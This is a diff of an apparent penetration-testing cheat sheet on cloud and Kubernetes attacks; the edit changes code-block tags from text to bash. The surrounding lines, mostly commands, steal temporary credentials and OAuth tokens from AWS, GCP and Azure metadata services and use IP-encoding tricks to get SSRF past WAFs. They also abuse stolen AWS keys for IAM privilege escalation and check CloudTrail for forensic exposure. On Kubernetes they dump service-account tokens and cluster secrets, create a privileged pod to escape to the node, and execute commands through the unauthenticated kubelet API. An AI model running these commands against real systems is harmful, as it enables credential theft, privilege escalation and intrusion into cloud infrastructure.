@@ -42,25 +42,25 @@ Metadata probes run from the relevant cloud workload and may be blocked by netwo
 <summary>AWS EC2 Metadata (IMDSv1)</summary>
 
 {% code title="List all available EC2 metadata categories" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/meta-data/
 ```
 {% endcode %}
 
 {% code title="List IAM roles attached to instance — response is the role name" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
 ```
 {% endcode %}
 
 {% code title="Get temporary AWS credentials (AccessKeyId, SecretAccessKey, Token) — CRITICAL" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/meta-data/iam/security-credentials/<ROLE_NAME>
 ```
 {% endcode %}
 
 {% code title="Instance network information" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/meta-data/hostname
 curl http://169.254.169.254/latest/meta-data/public-hostname
 curl http://169.254.169.254/latest/meta-data/public-ipv4
@@ -69,13 +69,13 @@ curl http://169.254.169.254/latest/meta-data/local-ipv4
 {% endcode %}
 
 {% code title="EC2 user-data — often contains bootstrap scripts with credentials or secrets" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/user-data
 ```
 {% endcode %}
 
 {% code title="Instance ID and region — needed for subsequent AWS API calls" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/meta-data/instance-id
 curl http://169.254.169.254/latest/meta-data/placement/region
 curl http://169.254.169.254/latest/meta-data/placement/availability-zone
@@ -83,13 +83,13 @@ curl http://169.254.169.254/latest/meta-data/placement/availability-zone
 {% endcode %}
 
 {% code title="IAM info — InstanceProfileArn reveals exact role and account ID" overflow="wrap" %}
-```text
+```bash
 curl http://169.254.169.254/latest/meta-data/iam/info
 ```
 {% endcode %}
 
 {% code title="IMDSv1 SSRF bypass via IP encoding tricks" overflow="wrap" %}
-```text
+```bash
 # Alternative IP encodings for SSRF WAF bypass:
 curl http://2130706433/latest/meta-data/  # 169.254.169.254 decimal
 curl http://0xa9fea9fe/latest/meta-data/  # hex
@@ -127,7 +127,7 @@ curl -s -H "X-aws-ec2-metadata-token: $TOKEN" \
 {% endcode %}
 
 {% code title="IMDSv2 SSRF bypass tricks — header injection and redirect following" overflow="wrap" %}
-```text
+```bash
 # IMDSv2 via SSRF — PUT with hop limit bypass:
 # IMDSv2 PUT requires TTL > 1 (packet hop) from the instance itself
 # If SSRF goes through a proxy that adds a hop, token request fails
@@ -140,7 +140,7 @@ curl -s -X PUT "http://169.254.169.254/latest/api/token" \
 {% endcode %}
 
 {% code title="Use stolen IMDSv2 credentials with AWS CLI to enumerate further" overflow="wrap" %}
-```text
+```bash
 # Use stolen credentials with AWS CLI:
 export AWS_ACCESS_KEY_ID=<AccessKeyId>
 export AWS_SECRET_ACCESS_KEY=<SecretAccessKey>
@@ -165,7 +165,7 @@ aws ec2 describe-instances
 <summary>AWS S3 &amp; IAM Enumeration</summary>
 
 {% code title="S3 bucket listing — try unauthenticated first, then with credentials" overflow="wrap" %}
-```text
+```bash
 # S3 bucket access check:
 curl -s https://<bucket_name>.s3.amazonaws.com/
 aws s3 ls s3://<bucket_name> --no-sign-request
@@ -189,7 +189,7 @@ aws s3 ls s3://<bucket_name>  # authenticated
 {% endcode %}
 
 {% code title="IAM user enumeration — what permissions does this user/role have?" overflow="wrap" %}
-```text
+```bash
 # IAM enumeration with stolen credentials:
 aws iam get-user
 aws iam list-attached-user-policies --user-name <user>
@@ -200,7 +200,7 @@ aws sts get-caller-identity
 {% endcode %}
 
 {% code title="IAM privilege escalation via policy manipulation" overflow="wrap" %}
-```text
+```bash
 # IAM privilege escalation paths:
 # If iam:CreatePolicyVersion:
 aws iam create-policy-version --policy-arn <arn> --policy-document file://admin.json --set-as-default
@@ -213,7 +213,7 @@ aws iam attach-user-policy --user-name <user> --policy-arn arn:aws:iam::aws:poli
 {% endcode %}
 
 {% code title="Check if CloudTrail logging is enabled — assess forensic risk" overflow="wrap" %}
-```text
+```bash
 # CloudTrail / logs check:
 aws cloudtrail describe-trails
 aws cloudtrail get-trail-status --name <trail_name>
@@ -228,7 +228,7 @@ aws cloudtrail get-trail-status --name <trail_name>
 <summary>GCP Instance Metadata</summary>
 
 {% code title="GCP metadata root endpoint — always requires Metadata-Flavor header" overflow="wrap" %}
-```text
+```bash
 # GCP IMDS requires Metadata-Flavor: Google header
 curl -s "http://metadata.google.internal/computeMetadata/v1/" \
   -H "Metadata-Flavor: Google"
@@ -236,14 +236,14 @@ curl -s "http://metadata.google.internal/computeMetadata/v1/" \
 {% endcode %}
 
 {% code title="GCP default service account OAuth2 token — high value target" overflow="wrap" %}
-```text
+```bash
 curl -s "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" \
   -H "Metadata-Flavor: Google"
 ```
 {% endcode %}
 
 {% code title="GCP service account email and OAuth scopes" overflow="wrap" %}
-```text
+```bash
 curl -s "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email" \
   -H "Metadata-Flavor: Google"
 
@@ -253,7 +253,7 @@ curl -s "http://metadata.google.internal/computeMetadata/v1/instance/service-acc
 {% endcode %}
 
 {% code title="GCP project ID — needed for subsequent API calls" overflow="wrap" %}
-```text
+```bash
 curl -s "http://metadata.google.internal/computeMetadata/v1/project/project-id" \
   -H "Metadata-Flavor: Google"
 
@@ -263,7 +263,7 @@ curl -s "http://metadata.google.internal/computeMetadata/v1/project/numeric-proj
 {% endcode %}
 
 {% code title="GCP instance attributes — kube-env on GKE nodes contains Kubernetes credentials" overflow="wrap" %}
-```text
+```bash
 curl -s "http://metadata.google.internal/computeMetadata/v1/instance/attributes/" \
   -H "Metadata-Flavor: Google"
 
@@ -275,7 +275,7 @@ curl -s "http://metadata.google.internal/computeMetadata/v1/instance/attributes/
 {% endcode %}
 
 {% code title="GCP metadata alternative IPs for SSRF WAF bypass" overflow="wrap" %}
-```text
+```bash
 # Alternative GCP metadata IPs for SSRF bypass:
 curl "http://metadata.google.internal/computeMetadata/v1/..." \
   -H "Metadata-Flavor: Google"
@@ -293,7 +293,7 @@ curl "http://0x69fea9fe/computeMetadata/v1/" \
 <summary>Azure IMDS</summary>
 
 {% code title="Azure IMDS instance endpoint — full instance metadata JSON" overflow="wrap" %}
-```text
+```bash
 # Azure IMDS requires Metadata: true header
 curl -s -H "Metadata: true" \
   "http://169.254.169.254/metadata/instance?api-version=2021-02-01"
@@ -301,21 +301,21 @@ curl -s -H "Metadata: true" \
 {% endcode %}
 
 {% code title="Azure Managed Identity access token for Azure management API — HIGH VALUE" overflow="wrap" %}
-```text
+```bash
 curl -s -H "Metadata: true" \
   "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
 ```
 {% endcode %}
 
 {% code title="Azure storage account token via Managed Identity" overflow="wrap" %}
-```text
+```bash
 curl -s -H "Metadata: true" \
   "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://storage.azure.com/"
 ```
 {% endcode %}
 
 {% code title="Azure Key Vault token via Managed Identity — access secrets" overflow="wrap" %}
-```text
+```bash
 curl -s -H "Metadata: true" \
   "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://vault.azure.net/"
 ```
@@ -339,7 +339,7 @@ curl -s -H "Authorization: Bearer $TOKEN" \
 <summary>Kubernetes Attack Payloads</summary>
 
 {% code title="K8s service account token — auto-mounted in every pod by default" overflow="wrap" %}
-```text
+```bash
 # Service account token location:
 cat /var/run/secrets/kubernetes.io/serviceaccount/token
 cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
@@ -360,7 +360,7 @@ curl -sSk -H "Authorization: Bearer $TOKEN" $APISOURCE/api/v1/namespaces/default
 {% endcode %}
 
 {% code title="Enumerate K8s secrets across all namespaces — contains other service tokens, passwords" overflow="wrap" %}
-```text
+```bash
 # Get all secrets in cluster (if permission allows):
 curl -sSk -H "Authorization: Bearer $TOKEN" \
   https://kubernetes.default.svc/api/v1/secrets | python3 -m json.tool
@@ -368,7 +368,7 @@ curl -sSk -H "Authorization: Bearer $TOKEN" \
 {% endcode %}
 
 {% code title="Create privileged K8s pod with host filesystem mount to escape to node" overflow="wrap" %}
-```text
+```bash
 # Create privileged pod for node escape:
 curl -sSk -H "Authorization: Bearer $TOKEN" \
   -H "Content-Type: application/json" \
@@ -379,7 +379,7 @@ curl -sSk -H "Authorization: Bearer $TOKEN" \
 {% endcode %}
 
 {% code title="Kubelet anonymous API — execute commands in any pod without authentication" overflow="wrap" %}
-```text
+```bash
 # Kubelet API (often unauthenticated on port 10250):
 curl -sk https://<NODE_IP>:10250/pods
 curl -sk https://<NODE_IP>:10250/run/<namespace>/<pod>/<container> \
